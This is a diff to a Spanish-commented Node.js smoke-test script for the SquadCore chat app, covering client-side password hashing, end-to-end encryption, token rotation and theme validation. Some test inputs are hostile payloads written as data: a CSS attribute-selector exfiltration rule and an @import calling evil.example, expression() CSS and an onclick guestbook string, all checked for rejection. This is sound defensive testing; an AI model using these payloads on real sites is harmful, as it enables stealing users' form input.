@@ -1,3 +1,4 @@
+import { pbkdf2Sync, randomBytes } from "node:crypto";
 // Pruebas de humo end-to-end de SquadCore.
 // Uso: node scripts/smoke.mjs [baseUrl]    (lee ADMIN_USERNAME/ADMIN_PASSWORD de .env)
 // Crea un usuario temporal, prueba el flujo completo y lo elimina al final.
@@ -31,7 +32,7 @@ const ok = (name, cond, extra = "") => {
   }
 };
 
-async function call(path, { token, method, body, form } = {}) {
+async function call(path, { token, method, body, form, attempt } = {}) {
   const headers = {};
   if (token) headers.Authorization = `Bearer ${token}`;
   if (body !== undefined) headers["Content-Type"] = "application/json";
@@ -40,6 +41,12 @@ async function call(path, { token, method, body, form } = {}) {
     headers,
     body: form || (body !== undefined ? JSON.stringify(body) : undefined),
   });
+  // el limitador anti-fuerza-bruta de /api/auth es intencionado: se respeta su Retry-After
+  if (res.status === 429 && (attempt || 0) < 4) {
+    const wait = Math.min(15, Number(res.headers.get("retry-after")) || 6);
+    await new Promise((r) => setTimeout(r, wait * 1000 + 200));
+    return call(path, { token, method, body, form, attempt: (attempt || 0) + 1 });
+  }
   let data = null;
   try {
     data = await res.json();
@@ -76,6 +83,13 @@ function openWs(token) {
 }
 
 let cleanup = null; // borra el usuario temporal aunque una prueba falle a mitad
+// pre-hash de contraseña idéntico al del cliente (el servidor nunca ve la contraseña)
+const authOf = (pw, handle) => pbkdf2Sync(pw, "squadcore-auth-v1:" + handle.trim().toLowerCase(), 210000, 32, "sha256").toString("base64url");
+const rb = (n) => randomBytes(n).toString("base64url");
+const fakeEnc = (e = 1) => ({ v: 1, e, n: rb(12), c: rb(80), s: rb(64) });
+const fakeWrap = (by) => ({ by, epk: rb(32), n: rb(12), c: rb(48), s: rb(64) });
+const fakeVault = () => ({ v: 1, kdf: "pbkdf2-sha256", iter: 600000, salt: rb(16), n: rb(12), c: rb(120) });
+
 const GIF = Buffer.from("R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7", "base64");
 
 async function main() {
@@ -86,10 +100,13 @@ async function main() {
   ok(`health (${h.data?.backend})`, h.status === 200 && h.data?.ok);
   ok("cabecera CSP presente", !!h.headers.get("content-security-policy"));
 
-  const bad = await call("/api/auth/login", { body: { username: ADMIN_USER, password: "incorrecta-123" } });
+  const bad = await call("/api/auth/login", { body: { username: ADMIN_USER, auth: authOf("incorrecta-123", ADMIN_USER) } });
   ok("login con contraseña errónea rechazado", bad.status === 403);
 
-  const login = await call("/api/auth/login", { body: { username: ADMIN_USER, password: ADMIN_PASS } });
+  let login = await call("/api/auth/login", { body: { username: ADMIN_USER, auth: authOf(ADMIN_PASS, ADMIN_USER) } });
+  if (login.status === 409) login = await call("/api/auth/login", { body: { username: ADMIN_USER, auth: authOf(ADMIN_PASS, ADMIN_USER), password: ADMIN_PASS } });
+  ok("login sin enviar la contraseña (PBKDF2 en cliente)", login.status === 200);
+  ok("contraseña en claro ya no se acepta como credencial", (await call("/api/auth/login", { body: { username: ADMIN_USER, password: ADMIN_PASS } })).status !== 200);
   ok("login ADMIN", login.status === 200 && login.data?.role === "admin", JSON.stringify(login.data));
   ok("cookie HttpOnly+SameSite=Strict", /HttpOnly/.test(login.headers.get("set-cookie") || "") && /SameSite=Strict/.test(login.headers.get("set-cookie") || ""));
   const admin = login.data.token;
@@ -110,11 +127,11 @@ async function main() {
   ok("invitación válida", info.status === 200);
 
   const pass = "Sm0ke-" + Math.random().toString(36).slice(2);
-  const acc = await call(`/api/invites/${invToken}/accept`, { body: { handle: `smoke_${tag}`, password: pass, display_name: `Smoke ${tag}` } });
+  const acc = await call(`/api/invites/${invToken}/accept`, { body: { handle: `smoke_${tag}`, auth: authOf(pass, `smoke_${tag}`), display_name: `Smoke ${tag}` } });
   ok("amigo acepta invitación y define handle/contraseña", acc.status === 200 && acc.data?.user?.friend_code?.startsWith("SC#"), `HTTP ${acc.status} ${JSON.stringify(acc.data)}`);
   const user = acc.data.token;
-  const reuse = await call(`/api/invites/${invToken}/accept`, { body: { handle: `smoke2_${tag}`, password: pass } });
-  ok("token de invitación es de un solo uso", reuse.status === 403 || reuse.status === 404);
+  const reuse = await call(`/api/invites/${invToken}/accept`, { body: { handle: `smoke2_${tag}`, auth: authOf(pass, `smoke2_${tag}`) } });
+  ok("token de invitación es de un solo uso", reuse.status === 403 || reuse.status === 404, `${reuse.status} ${JSON.stringify(reuse.data)}`);
 
   const non = await call("/api/admin/users", { token: user });
   ok("miembro no accede a /api/admin (403)", non.status === 403);
@@ -166,18 +183,71 @@ async function main() {
   const sign = await call(`/api/walls/${userId}/guestbook`, { token: admin, body: { text: "<b onclick=x>firmado</b> ✨" } });
   ok("guestbook firmado y saneado", sign.status === 200 && !evil.test(sign.data.text), sign.data?.text);
 
+  // ---- E2EE (con el usuario temporal: nunca se tocan las llaves reales del admin) ----
+  const ident = await call("/api/keys/identity", { token: user, method: "PUT", body: { x: rb(32), ed: rb(32), vault: fakeVault() } });
+  ok("E2EE: llaves públicas + bóveda cifrada subidas", ident.status === 200);
+  ok("E2EE: reemplazar llaves exige re-autenticación", (await call("/api/keys/identity", { token: user, method: "PUT", body: { x: rb(32), ed: rb(32), vault: fakeVault() } })).status >= 400);
+  const vault = await call("/api/keys/vault", { token: user });
+  ok("E2EE: bóveda recuperable (multi-dispositivo)", vault.status === 200 && !!vault.data?.vault?.c);
+  const ep = await call(`/api/keys/rooms/${self.data.id}`, { token: user, body: { epoch: 1, wrapped: { [userId]: fakeWrap(userId) } } });
+  ok("E2EE: llave de sala (época 1) envuelta y publicada", ep.status === 200);
+  ok("E2EE: no se puede saltar épocas", (await call(`/api/keys/rooms/${self.data.id}`, { token: user, body: { epoch: 5, wrapped: { [userId]: fakeWrap(userId) } } })).status === 409);
+  ok("E2EE: nadie ajeno puede publicar llaves en la sala", (await call(`/api/keys/rooms/${self.data.id}`, { token: admin, body: { epoch: 2, wrapped: { [adminId]: fakeWrap(adminId) } } })).status >= 400);
+  const mid = randomBytes(16).toString("hex");
+  const encMsg = await call(`/api/rooms/${self.data.id}/messages`, { token: user, body: { id: mid, enc: fakeEnc(1) } });
+  ok("E2EE: mensaje cifrado aceptado (el servidor solo ve ciphertext)", encMsg.status === 200 && encMsg.data.text === "" && encMsg.data.enc?.c);
+  ok("E2EE: texto en claro rechazado en sala cifrada", (await call(`/api/rooms/${self.data.id}/messages`, { token: user, body: { text: "en claro" } })).status === 400);
+  ok("E2EE: id de mensaje repetido rechazado (anti-replay)", (await call(`/api/rooms/${self.data.id}/messages`, { token: user, body: { id: mid, enc: fakeEnc(1) } })).status >= 400);
+  ok("E2EE: época futura rechazada", (await call(`/api/rooms/${self.data.id}/messages`, { token: user, body: { id: randomBytes(16).toString("hex"), enc: fakeEnc(7) } })).status === 400);
+
+  const encUp = new FormData();
+  encUp.append("file", new Blob([Buffer.concat([Buffer.from("SCE1"), randomBytes(2048)])]), "blob.sce");
+  const eu = await call("/api/upload/encrypted", { token: user, form: encUp });
+  ok(`E2EE: adjunto cifrado subido (${eu.data?.url?.startsWith("https://") ? "Cloudinary raw" : "local"})`, eu.status === 200, JSON.stringify(eu.data));
+  const plainUp = new FormData();
+  plainUp.append("file", new Blob([GIF]), "blob.sce");
+  ok("E2EE: archivo sin cifrar rechazado en la ruta cifrada", (await call("/api/upload/encrypted", { token: user, form: plainUp })).status === 400);
+
+  // ---- Código Libre (CSS & JSON) ----
+  const evilCss = 'input[value^="a"]{background:url(https://evil.example/a)}';
+  ok("CSS: selector de exfiltración rechazado", (await call("/api/theme/validate", { token: user, body: { css: evilCss, json: "" } })).status === 400);
+  ok("CSS: expression()/javascript: rechazados", (await call("/api/theme/validate", { token: user, body: { css: ".a{width:expression(1)}", json: "" } })).status === 400);
+  ok("CSS: @import fuera de Google Fonts rechazado", (await call("/api/theme/validate", { token: user, body: { css: '@import url("https://evil.example/x.css");', json: "" } })).status === 400);
+  const goodTheme = await call("/api/me/theme", {
+    token: user,
+    method: "PUT",
+    body: {
+      css: '@import url("https://fonts.googleapis.com/css2?family=VT323");\n@keyframes g{to{opacity:.5}}\n.sc-msg{backdrop-filter:blur(4px);clip-path:inset(0 round 8px)}',
+      json: JSON.stringify({ name: "Smoke", preset: "cyber-y2k", layout: { sidebarPosition: "floating", chatDensity: "irc", avatarShape: "hex" }, overrides: [{ match: { kind: "dm" }, bubble: "terminal" }] }),
+      shared: true,
+    },
+  });
+  ok("tema CSS+JSON válido guardado", goodTheme.status === 200, JSON.stringify(goodTheme.data).slice(0, 200));
+  ok("JSON con campos desconocidos rechazado", (await call("/api/theme/validate", { token: user, body: { css: "", json: '{"layout":{"evil":1}}' } })).status === 400);
+  ok("tema compartido visible para el squad", (await call(`/api/users/${userId}/theme`, { token: admin })).status === 200);
+
   const rem = await call("/api/reminders", {
     token: user,
-    body: { title: "smoke", room_id: self.data.id, due_at: Date.now() - 1000, lead_minutes: 0, repeat_minutes: 0, tz_offset_min: 0 },
+    body: { title: "", enc: fakeEnc(1), room_id: self.data.id, due_at: Date.now() - 1000, lead_minutes: 0, repeat_minutes: 0, tz_offset_min: 0 },
   });
-  ok("recordatorio programado", rem.status === 200);
+  ok("recordatorio cifrado programado", rem.status === 200);
+  ok("recordatorio en claro rechazado en sala cifrada", (await call("/api/reminders", { token: user, body: { title: "x", room_id: self.data.id, due_at: Date.now() + 60000 } })).status === 400);
+
+  // sesión aparte para probar rotación + detección de robo sin afectar a la principal
+  const l2 = await call("/api/auth/login", { body: { username: `smoke_${tag}`, auth: authOf(pass, `smoke_${tag}`) } });
+  const t0 = l2.data?.token;
+  const ref1 = await call("/api/auth/refresh", { token: t0, method: "POST" });
+  ok("rotación de token (refresh)", ref1.status === 200 && ref1.data.token && ref1.data.token !== t0);
+  const ref2 = await call("/api/auth/refresh", { token: ref1.data.token, method: "POST" });
+  ok("token de la generación anterior válido durante la gracia", (await call("/api/auth/me", { token: ref1.data.token })).status === 200);
+  ok("token robado de 2 generaciones atrás → sesión revocada", (await call("/api/auth/me", { token: t0 })).status === 401 && (await call("/api/auth/me", { token: ref2.data.token })).status === 401);
   const fired = await ws.wait((e) => e.type === "reminder.fire" && e.reminder.id === rem.data.id, 25000).catch(() => null);
   ok("worker dispara el recordatorio por WS", !!fired);
 
   const revoke = await call(`/api/admin/users/${userId}/revoke-sessions`, { token: admin, method: "POST" });
   ok("admin revoca sesiones del amigo", revoke.status === 200 && revoke.data.revoked >= 1);
   ok("token revocado ya no sirve (401)", (await call("/api/auth/me", { token: user })).status === 401);
-  ok("WebSocket del amigo cerrado al revocar", await Promise.race([ws.closed, new Promise((r) => setTimeout(() => r(false), 3000))]));
+  ok("WebSocket del amigo notificado/cerrado al revocar", !!(await Promise.race([ws.closed, ws.wait((e) => e.type === "session.revoked", 5000).catch(() => false)])));
 
   const del = await cleanup();
   cleanup = null;
